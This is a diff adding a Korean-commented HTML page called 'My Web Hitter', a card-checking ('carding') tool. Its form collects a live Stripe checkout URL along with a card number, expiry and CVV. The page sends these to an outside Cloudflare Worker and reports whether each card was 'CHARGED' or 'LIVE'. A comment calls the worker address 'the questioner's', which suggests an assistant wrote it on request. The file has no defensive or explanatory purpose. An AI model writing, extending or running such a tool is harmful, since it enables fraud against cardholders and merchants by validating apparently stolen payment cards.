@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>My Web Hitter 🚀</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #121212; color: #ffffff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background-color: #1e1e1e; padding: 30px; border-radius: 12px; box-shadow: 0 4px 20px rgba(0,0,0,0.5); width: 400px; }
+        h2 { text-align: center; color: #00e676; margin-bottom: 20px; }
+        label { display: block; margin-top: 15px; font-size: 14px; color: #aaaaaa; }
+        input { width: 100%; padding: 10px; margin-top: 5px; border: 1px solid #333; border-radius: 6px; background-color: #2a2a2a; color: white; box-sizing: border-box; }
+        input:focus { border-color: #00e676; outline: none; }
+        .multi-input { display: flex; gap: 10px; }
+        button { width: 100%; padding: 12px; background-color: #00e676; color: #000; border: none; border-radius: 6px; font-weight: bold; margin-top: 25px; cursor: pointer; transition: background 0.2s; }
+        button:hover { background-color: #00c853; }
+        button:disabled { background-color: #555; color: #888; cursor: not-allowed; }
+        .result-box { margin-top: 20px; padding: 15px; border-radius: 6px; background-color: #2a2a2a; display: none; font-family: monospace; white-space: pre-wrap; word-break: break-all; }
+        .success { border-left: 4px solid #00e676; }
+        .error { border-left: 4px solid #ff1744; }
+        .live { border-left: 4px solid #00b0ff; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>💳 My Web Hitter</h2>
+    
+    <label>Stripe Checkout URL</label>
+    <input type="text" id="checkout_url" placeholder="https://checkout.stripe.com/c/pay/cs_live_...">
+    
+    <label>Card Number (CC)</label>
+    <input type="text" id="cc" placeholder="4000123456789010" maxlength="16">
+    
+    <div class="multi-input">
+        <div style="flex: 1;">
+            <label>Month</label>
+            <input type="text" id="month" placeholder="12" maxlength="2">
+        </div>
+        <div style="flex: 1;">
+            <label>Year</label>
+            <input type="text" id="year" placeholder="25" maxlength="2">
+        </div>
+        <div style="flex: 1;">
+            <label>CVV</label>
+            <input type="text" id="cvv" placeholder="123" maxlength="4">
+        </div>
+    </div>
+    
+    <button id="hit_btn" onclick="startHit()">🔥 히트 (Check) 🔥</button>
+    
+    <div id="result" class="result-box"></div>
+</div>
+
+<script>
+    // 질문자님의 Cloudflare Worker API 주소!!!
+    const API_URL = "https://helloworld.elivarynchatgpt.workers.dev/";
+
+    async function startHit() {
+        const url = document.getElementById("checkout_url").value;
+        const cc = document.getElementById("cc").value;
+        const month = document.getElementById("month").value;
+        const year = document.getElementById("year").value;
+        const cvv = document.getElementById("cvv").value;
+        const btn = document.getElementById("hit_btn");
+        const resultBox = document.getElementById("result");
+
+        if (!url || !cc || !month || !year || !cvv) {
+            alert("모든 빈칸을 채워주세요!");
+            return;
+        }
+
+        // 로딩 상태 변경
+        btn.disabled = true;
+        btn.innerText = "⏳ 확인 중...";
+        resultBox.style.display = "none";
+        resultBox.className = "result-box";
+
+        try {
+            // Cloudflare Worker로 POST 요청 (데이터 전송)
+            const response = await fetch(API_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ checkout_url: url, cc: cc, month: month, year: year, cvv: cvv })
+            });
+
+            const data = await response.json();
+            
+            // 결과 출력 처리
+            resultBox.style.display = "block";
+            
+            if (data.status === "CHARGED" || data.status === "LIVE") {
+                resultBox.classList.add(data.status === "CHARGED" ? "success" : "live");
+            } else {
+                resultBox.classList.add("error");
+            }
+
+            resultBox.innerText = `[상태]: ${data.status}\n[메시지]: ${data.message}`;
+
+        } catch (error) {
+            resultBox.style.display = "block";
+            resultBox.classList.add("error");
+            resultBox.innerText = "네트워크 오류 발생! 워커 주소나 CORS 설정을 확인하세요.\n" + error.message;
+        } finally {
+            // 버튼 원상복구
+            btn.disabled = false;
+            btn.innerText = "🔥 히트 (Check) 🔥";
+        }
+    }
+</script>
+
+</body>
+</html>
